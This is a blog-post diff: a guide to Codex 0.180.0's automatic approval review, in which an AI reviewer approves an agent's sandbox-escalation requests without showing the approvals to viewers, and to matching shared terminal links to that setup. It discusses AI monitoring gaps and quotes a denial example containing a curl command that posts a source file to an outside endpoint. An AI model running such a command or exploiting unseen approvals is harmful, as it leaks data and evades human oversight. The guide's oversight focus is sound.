@@ -1,0 +1,147 @@
+<p>OpenAI released <a href="https://github.com/openai/codex/releases/tag/rust-v0.180.0">Codex 0.180.0</a> on December 23. One line in the notes changes who answers when Codex asks to go past its sandbox: "Eligible <code>workspace-write</code> sessions now default to automatic approval review". Requests that used to stop and wait for you can now go to a second AI model, which answers and lets the work continue.</p>
+
+<p>If you share a Codex terminal so that somebody can watch it, this matters in a second way. When the reviewer says no, Codex prints a warning. When it says yes, it prints nothing. A <a href="https://raw.githubusercontent.com/openai/codex/rust-v0.180.0/codex-rs/tui/src/chatwidget/tests/guardian.rs">test in the release source</a> checks for this, under the name <code>guardian_approved_exec_is_hidden_from_history</code>. A person following along in a browser gets no line telling them that a request was made or who approved it.</p>
+
+<p>This guide shows how to find out which reviewer your session has, how to choose one on purpose, and which kind of shell link fits each choice.</p>
+
+<section>
+<h2>Step 1: See if the new default applies to you</h2>
+
+<p>On the computer that runs Codex:</p>
+
+<pre><code>codex --version</code></pre>
+
+<p>Before 0.180.0, Codex asked you unless your configuration or a managed policy named another reviewer. From 0.180.0, the <a href="https://github.com/openai/codex/pull/68884">pull request</a> behind the change lists what makes a session eligible. All of these have to be true:</p>
+
+<ul>
+<li>No reviewer is configured. An explicit choice of yours is respected, and so are rules set by your organization.</li>
+<li>Codex is using OpenAI as its provider, at OpenAI's own API address.</li>
+<li>The automatic review feature is on. In this release it is on by default.</li>
+<li>The approval policy is one the reviewer supports, which means <code>on-request</code> or a granular policy.</li>
+<li>The session's permissions work out to <code>workspace-write</code>, where Codex can edit the project but has to ask for more.</li>
+</ul>
+
+<p>That last pair is common. OpenAI's <a href="https://learn.chatgpt.com/docs/agent-approvals-security">approvals page</a> says Codex recommends <code>workspace-write</code> with on-request approvals for folders under version control. The separate <a href="https://learn.chatgpt.com/docs/sandboxing/auto-review">Auto-review page</a> still said on December 23 that the CLI asks you unless you configure something else, which was true of earlier versions. Check your own session and don't go by either page.</p>
+</section>
+
+<section>
+<h2>Step 2: Ask the session who reviews</h2>
+
+<p>Start Codex in your project and type this into it:</p>
+
+<pre><code>/status</code></pre>
+
+<p>Look at the Permissions line. With the automatic reviewer it reads:</p>
+
+<pre><code>  Permissions:     Workspace (Approve for me)</code></pre>
+
+<p>"Approve for me" is Codex's name for automatic review. "Ask for approval" is the name for asking you. Typing <code>/permissions</code> opens a menu with both, plus Full Access and possibly Read Only, and marks the current one.</p>
+
+<p>Do this for resumed work as well. Codex saves the reviewer with a conversation and restores it on resume when you don't pass one, so an old conversation and a new one in the same folder can differ.</p>
+</section>
+
+<section>
+<h2>Step 3: Choose the reviewer on purpose</h2>
+
+<p>To be asked yourself in new sessions, put this line in <code>~/.codex/config.toml</code>:</p>
+
+<pre><code>approvals_reviewer = "user"</code></pre>
+
+<p>Place it above the first line in square brackets. In TOML, <a href="https://toml.io/en/v1.0.0#table">everything after a table header belongs to that table</a>, so a line added at the bottom of the file can end up inside some project's settings. For automatic review, use <code>"auto_review"</code>. For a session that is already open, pick the mode from <code>/permissions</code>.</p>
+
+<p>Then run <code>/status</code> again. Your personal file is not the last word: a profile or a command line option <a href="https://learn.chatgpt.com/docs/config-file/config-basic">takes precedence over it</a>, and a managed requirement can rule your choice out.</p>
+
+<p>Which one to choose is a real question. OpenAI's <a href="https://openai.com/safety-alignment/auto-review/">write-up from April</a> reports that the reviewer approves around 99% of what it is sent, and that sessions stop for a person roughly 200 times less often than with manual approval. It also says automatic review should not be treated as a guarantee of security. People are not strict reviewers either. Anthropic says users of Claude Code <a href="https://www.anthropic.com/engineering/claude-code-auto-mode">accept 93% of permission prompts</a>, and describes how attention fades as the prompts pile up.</p>
+
+<p>My own preference is automatic review for work confined to one repository, and asking me for anything near production credentials or a shared branch. OWASP's advice on <a href="https://genai.owasp.org/llmrisk/llm062025-excessive-agency/">excessive agency</a> draws a similar line: a human should approve high-impact actions before they happen.</p>
+</section>
+
+<section>
+<h2>Step 4: Match the link to the reviewer</h2>
+
+<p>shell runs Codex on your computer and prints a browser link for it. The link comes in two kinds, and you pick one when you start.</p>
+
+<p><strong>If the reviewer is automatic, share a view-only link.</strong> No prompt is waiting for your viewers, so they have no reason to type:</p>
+
+<pre><code>shell --read-only --name billing-watch -- codex --sandbox workspace-write</code></pre>
+
+<p><strong>If you are the reviewer and will be away from the desk, use an interactive link</strong> and keep it to yourself:</p>
+
+<pre><code>shell --name billing-pair -- codex --sandbox workspace-write</code></pre>
+
+<p>Both print a link and a password. <code>--name</code> is the label you will see later, and everything after <code>--</code> is the Codex command. Check the Access line before you send anything. It says <code>view only</code> for the first command and <code>view and type</code> for the second. To check later:</p>
+
+<pre><code>shell list</code></pre>
+
+<pre><code>ID          NAME           ...  ACCESS            COMMAND
+4f8c21ab90  billing-watch  ...  view-only+e2ee    codex --sandbox workspace-write
+b7d03e65c2  billing-pair   ...  interactive+e2ee  codex --sandbox workspace-write</code></pre>
+
+<p>That output is shortened. I ran these commands on macOS with a stand-in program called <code>codex</code> and a local test relay, and the IDs above are invented.</p>
+
+<p>View only applies to every browser, including the one on your phone. You can still type from the computer itself with <code>shell attach</code> and the first six characters of the ID. Press Ctrl-X, then D to leave Codex running. The <a href="/cli/">command reference</a> has the rest.</p>
+
+<p>The kind of link is set when the session starts, and there is no shell command to change it. To switch, quit Codex, then start it again under a new link with <code>codex resume</code> as the command, and check <code>/status</code> once more.</p>
+
+<div class="callout"><strong>An interactive link lets its holder speak as you.</strong> Codex's <a href="https://raw.githubusercontent.com/openai/codex/rust-v0.180.0/codex-rs/prompts/templates/guardian/policy_template.md">instructions to the reviewer</a> treat user messages as trusted content that can authorize an action. A message typed in a shared browser page reaches Codex as ordinary keyboard input, so it counts as a message from you. The same person could open <code>/permissions</code> and choose Full Access. Give out view-only links unless you would hand over the keyboard.</div>
+</section>
+
+<section>
+<h2>Step 5: Tell your viewers what they will see</h2>
+
+<p>Someone watching an automatic session should know how to read it. This is what 0.180.0 shows:</p>
+
+<ul>
+<li><strong>While a review runs</strong>, the status line reads "Reviewing approval request". It is there for as long as the review takes, and a review is cut off at 90 seconds.</li>
+<li><strong>Approved:</strong> the status line goes back to normal. Nothing is added to the conversation.</li>
+<li><strong>Denied:</strong> a warning with the risk level and the reason, then a line that starts with "✗ Request denied for codex to run" and the command.</li>
+<li><strong>Timed out:</strong> a similar pair of lines that say so. The action does not run.</li>
+</ul>
+
+<p>Here is a denial, adapted from one of the project's test files:</p>
+
+<pre><code>⚠ Automatic approval review denied (risk: high): The planned action would
+  transmit the full contents of a workspace source file to an external and
+  untrusted endpoint.
+
+✗ Request denied for codex to run curl -sS -X POST --data-binary
+  @src/rates.py https://example.com</code></pre>
+
+<p>After a denial, Codex is told to look for a safer way or stop and ask. For most models it ends the turn after three denials in a row, or ten in the last 50 reviews. If you disagree with a denial, type <a href="https://learn.chatgpt.com/docs/developer-commands"><code>/approve</code></a> to pick it from a list and allow one retry. The reviewer looks at that retry too, and can refuse again. On a view-only session this has to be done at the computer, through <code>shell attach</code>.</p>
+</section>
+
+<section>
+<h2>Step 6: Try it with something harmless</h2>
+
+<p>Before a real task, ask Codex to create an empty file outside the project:</p>
+
+<pre><code>Create an empty file called codex-review-test in my home folder.</code></pre>
+
+<p>Your home folder is normally outside what <code>workspace-write</code> may change, so Codex should have to ask. If you are the reviewer, a prompt should appear, and on an interactive link you can answer it from your phone. If the reviewer is automatic, the file should simply appear, because the reviewer's instructions say that creating a single local file is usually low risk. Keep the browser page open while you try it and notice how little it shows. Delete the file afterwards.</p>
+
+<p>I have not run this against a live Codex session. If you get a prompt where you expected none, or the other way round, <code>/status</code> tells you which mode you are really in.</p>
+</section>
+
+<section>
+<h2>What this setup does not do</h2>
+
+<ul>
+<li>shell does not know who approved what. It carries the terminal's output, so if Codex prints nothing about an approval, no viewer sees one.</li>
+<li>A shared screen is not a record. NIST describes an <a href="https://csrc.nist.gov/glossary/term/audit_trail">audit trail</a> as a chronological record good enough to reconstruct what happened, and OWASP's <a href="https://cheatsheetseries.owasp.org/cheatsheets/Logging_Cheat_Sheet.html">logging advice</a> wants each event to say who acted, "human or machine user". A browser view does neither.</li>
+<li>shell sends no alert when a review is denied. Someone has to be looking.</li>
+<li>A view-only link stops typing. It does not hide anything, so a secret printed in the terminal reaches every viewer.</li>
+<li>This guide covers interactive Codex only. <code>codex exec</code> has its own <a href="https://github.com/openai/codex/pull/68935"><code>--approvals-reviewer</code> option</a>, and with a human reviewer it rejects approval requests, because nobody is there to answer.</li>
+</ul>
+
+<p>For the reasoning behind view-only links, read <a href="/blog/a-read-only-terminal-link-for-your-coding-agent-after-plugin4shell/">a read-only terminal link for your coding agent</a>. If you have already sent the wrong kind, <a href="/blog/how-to-revoke-a-shared-terminal-link-without-killing-the-process-behind-it/">revoke the link and keep the process</a>. The <a href="/security/">security page</a> covers what the relay can see, and the code is in the <a href="https://github.com/TeoSlayer/shell.online">shell.online repository</a>.</p>
+</section>
+
+<section>
+<h2>Approvals that leave a trace</h2>
+
+<p>shell.online is made by the developers of Pilot Protocol, a network for agents on different machines, and approvals come up there as well. When one agent asks to connect to another, the request waits in a pending list with a written justification. The <a href="https://pilotprotocol.network/docs/trust">trust documentation</a> shows that each trusted peer is then listed with an <code>approved_at</code> time. If you run your own registry, its <a href="https://pilotprotocol.network/docs/enterprise-audit">audit log</a> records each state change as an event with a timestamp and the agent involved.</p>
+
+<p>NIST's entry on <a href="https://csrc.nist.gov/glossary/term/separation_of_duty">separation of duty</a> gives the example that the person who authorizes a paycheck should not also prepare it. A second model reviewing the first follows the same idea. It helps more when the people watching can tell that it happened, and for now you have to tell them.</p>
+</section>
+
+<div class="cta"><h3>Share your next Codex session view only</h3><p>Install shell, check <code>/status</code>, and send a link that lets people watch without typing.</p><a href="/docs/">Read the quick start</a></div>
